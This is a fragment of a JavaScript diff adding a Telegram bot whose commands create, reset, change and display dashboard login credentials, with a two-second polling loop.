+  1420→          `📧 <b>Email:</b> <code>${newEmail}</code>\n` +
+  1421→          `🔑 <b>Password:</b> <code>${newPassword}</code>\n\n` +
+  1422→          `Use these credentials at <code>/login</code> to access the dashboard.\n` +
+  1423→          `The login URL will be a 50-char hashed token (valid for 8 hours).`
+  1424→        );
+  1425→      } else if (command === '/changepass') {
+  1426→        if (!dashboardCreds) {
+  1427→          await sendTelegramMessage(chatId,
+  1428→            '❌ No login exists yet. Use <code>/createlogin</code> first to create one.'
+  1429→          );
+  1430→        } else {
+  1431→          // Generate new password, keep the same email
+  1432→          const newPassword = generateRandomPassword();
+  1433→          dashboardCreds.password = newPassword;
+  1434→          dashboardCreds.updatedAt = Date.now();
+  1435→          saveDashboardCreds();
+  1436→
+  1437→          await sendTelegramMessage(chatId,
+  1438→            `✅ <b>Password changed successfully!</b>\n\n` +
+  1439→            `📧 <b>Email (unchanged):</b> <code>${dashboardCreds.email}</code>\n` +
+  1440→            `🔑 <b>New Password:</b> <code>${newPassword}</code>\n\n` +
+  1441→            `Use these credentials at <code>/login</code> to access the dashboard.`
+  1442→          );
+  1443→        }
+  1444→      } else if (command === '/showlogin') {
+  1445→        if (!dashboardCreds) {
+  1446→          await sendTelegramMessage(chatId,
+  1447→            '❌ No login exists yet. Use <code>/createlogin</code> to create one.'
+  1448→          );
+  1449→        } else {
+  1450→          await sendTelegramMessage(chatId,
+  1451→            `📋 <b>Current Login Credentials</b>\n\n` +
+  1452→            `📧 <b>Email:</b> <code>${dashboardCreds.email}</code>\n` +
+  1453→            `🔑 <b>Password:</b> <code>${dashboardCreds.password}</code>\n\n` +
+  1454→            `Created: ${new Date(dashboardCreds.createdAt).toLocaleString()}\n` +
+  1455→            `Updated: ${new Date(dashboardCreds.updatedAt).toLocaleString()}`
+  1456→          );
+  1457→        }
+  1458→      } else if (command === '/help' || command === '/start') {
+  1459→        await sendTelegramMessage(chatId,
+  1460→          `🤖 <b>Bot Commands</b>\n\n` +
+  1461→          `<code>/createlogin</code> — Create a new login (random email + password)\n` +
+  1462→          `<code>/resetlogin</code> — Reset login (new random email + password)\n` +
+  1463→          `<code>/changepass</code> — Change password (keeps same email)\n` +
+  1464→          `<code>/showlogin</code> — Show current login credentials\n` +
+  1465→          `<code>/help</code> — Show this help message`
+  1466→        );
+  1467→      }
+  1468→      // Unknown commands are silently ignored
+  1469→    }
+  1470→  } catch (e) {
+  1471→    // Timeout is expected (long polling) — only log real errors
+  1472→    if (e instanceof Error && !e.message.includes('abort')) {
+  1473→      console.error('[Telegram Bot] Polling error:', e.message);
+  1474→    }
+  1475→  } finally {
+  1476→    telegramPollingActive = false;
+  1477→  }
+  1478→}
+  1479→
+  1480→// Start polling loop (every 2 seconds when not actively long-polling)
+  1481→setInterval(pollTelegramUpdates, 2000);
+  1482→console.log('[Telegram Bot] Command polling started (commands: /createlogin, /resetlogin, /changepass, /showlogin, /help)');
+  1483→
